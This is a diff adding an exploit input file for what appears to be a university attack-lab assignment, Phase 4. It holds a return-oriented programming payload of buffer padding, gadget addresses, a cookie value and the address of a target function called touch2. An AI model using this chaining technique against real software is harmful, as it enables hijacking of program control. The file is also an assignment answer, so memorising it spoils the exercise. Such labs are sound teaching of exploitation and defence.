@@ -1,0 +1,26 @@
+/* Phase 4: ROP attack to call touch2 */
+/* Cookie: 0x47db4e3a */
+/* Gadget 1 (popq %rax): 0x555555555d1e */
+/* Gadget 2 (movq %rax, %rdi): 0x555555555d0d */
+/* touch2: 0x555555555b96 */
+
+/* 56 bytes buffer padding */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+
+/* Gadget 1: popq %rax; ret */
+1e 5d 55 55 55 55 00 00
+
+/* Cookie value */
+3a 4e db 47 00 00 00 00
+
+/* Gadget 2: movq %rax, %rdi; ret */
+0d 5d 55 55 55 55 00 00
+
+/* touch2 address */
+96 5b 55 55 55 55 00 00
